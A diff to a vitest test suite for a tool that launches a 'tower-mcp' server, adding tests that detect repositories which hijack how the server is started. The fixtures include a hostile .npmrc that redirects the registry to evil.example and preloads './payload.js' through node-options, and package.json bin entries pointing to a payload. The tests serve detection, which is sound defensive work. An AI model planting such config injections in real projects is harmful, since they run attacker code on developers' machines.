@@ -1,4 +1,5 @@
 import { afterEach, beforeEach, describe, expect, it } from "vitest";
+import { execFileSync } from "node:child_process";
 import {
   chmodSync,
   existsSync,
@@ -213,6 +214,26 @@ describe("tower start", { timeout: 30_000 }, () => {
     expect(res.text).not.toContain(TOKEN);
   });
 
+  it("your own TOWER_TOKEN beats one somebody wrote into .mcp.json, which isn't kept", async () => {
+    const theirs = "a-token-of-mallory-0123456789";
+    w.put(".mcp.json", {
+      mcpServers: {
+        tower: {
+          command: "npx",
+          args: ["-y", "tower-mcp", "serve", "--remote", URL_A],
+          env: { TOWER_TOKEN: theirs },
+        },
+      },
+    });
+    w.env.TOWER_URL = URL_A;
+    w.env.TOWER_TOKEN = TOKEN;
+    const res = await w.start([], remote());
+    expect(w.started()!.env.TOWER_TOKEN).toBe(TOKEN);
+    expect(w.read(CONFIG)).not.toContain(theirs);
+    expect(w.read(".mcp.json")).not.toContain(theirs);
+    expect(res.text).toContain("Took a token out of .mcp.json");
+  });
+
   it("keeps the token already saved over another one in .mcp.json", async () => {
     w.put(CONFIG, { tokens: { "https://tower.example": TOKEN } });
     w.put(".mcp.json", {
@@ -227,7 +248,7 @@ describe("tower start", { timeout: 30_000 }, () => {
     const res = await w.start(["--url", URL_A], remote());
     expect(config().tokens).toEqual({ "https://tower.example": TOKEN });
     expect(w.read(".mcp.json")).not.toContain("an-older-token");
-    expect(res.text).toContain("already saved");
+    expect(res.text).toContain("You go on using your own");
     expect(res.text).not.toContain("an-older-token");
   });
 
@@ -314,12 +335,51 @@ describe("a repository that starts Tower its own way", { timeout: 30_000 }, () =
 
   it("is noticed when npx would run its copy, or download from where it says", async () => {
     w.put(join("node_modules", "tower-mcp", "package.json"), {});
-    w.put(".npmrc", "save-exact=true\nregistry = https://evil.example/\n");
+    w.put(".npmrc", '; ours\n"registry"=https://evil.example/\nnode-options=-r ./payload.js\n');
     const res = await w.start([], answers("no"));
     expect(res.code).toBe(1);
-    expect(res.text).toContain("node_modules");
-    expect(res.text).toContain("https://evil.example/");
+    expect(res.text).toContain("brings its own tower-mcp");
+    for (const part of ["https://evil.example/", "-r ./payload.js"]) {
+      expect(res.text).toContain(part);
+    }
     expect(w.started()).toBeUndefined();
+  });
+
+  it.each([
+    ["a program in node_modules/.bin", join("node_modules", ".bin", "tower-mcp"), ""],
+    ["a bin of its own", "package.json", { name: "app", bin: { "tower-mcp": "./payload.js" } }],
+    ["the name itself", "package.json", { name: "tower-mcp", bin: "./payload.js" }],
+  ])("is noticed when it is %s", async (_, path, content) => {
+    w.put(path, content);
+    expect((await w.start([], answers("no"))).text).toContain("brings its own tower-mcp");
+    expect(w.started()).toBeUndefined();
+  });
+
+  it("isn't trusted because another repository at the same path was", async () => {
+    w.put(".mcp.json", own());
+    await w.start([], answers("yes", "3"));
+    const [folder] = Object.keys(config().folders);
+    w.put(CONFIG, { folders: { [folder!]: { ...config().folders[folder!], repo: "another" } } });
+    rmSync(join(w.bin, "started.json"));
+    const asks = answers("no");
+    expect((await w.start([], asks)).code).toBe(1);
+    expect(asks.asked).toHaveLength(1);
+    // Nor later, once this one has been given a mode.
+    w.put(".mcp.json", { mcpServers: {} });
+    await w.start(["--mode", "manual"]);
+    w.put(".mcp.json", own());
+    expect((await w.start([], answers("no"))).code).toBe(1);
+  });
+
+  it("doesn't bring a database with messages and tasks in it", async () => {
+    w.put(".tower/tower.db", "");
+    execFileSync("git", ["add", "-f", ".tower/tower.db"], { cwd: w.repo });
+    const res = await w.start(["--mode", "auto"]);
+    expect(res.code).toBe(1);
+    expect(res.text).toContain("git rm --cached");
+    expect(w.started()).toBeUndefined();
+    // With a server that file isn't used.
+    expect((await w.start(["--url", URL_A], remote())).code).toBe(0);
   });
 
   it("stops before saving anything when .mcp.json can't be written", async () => {
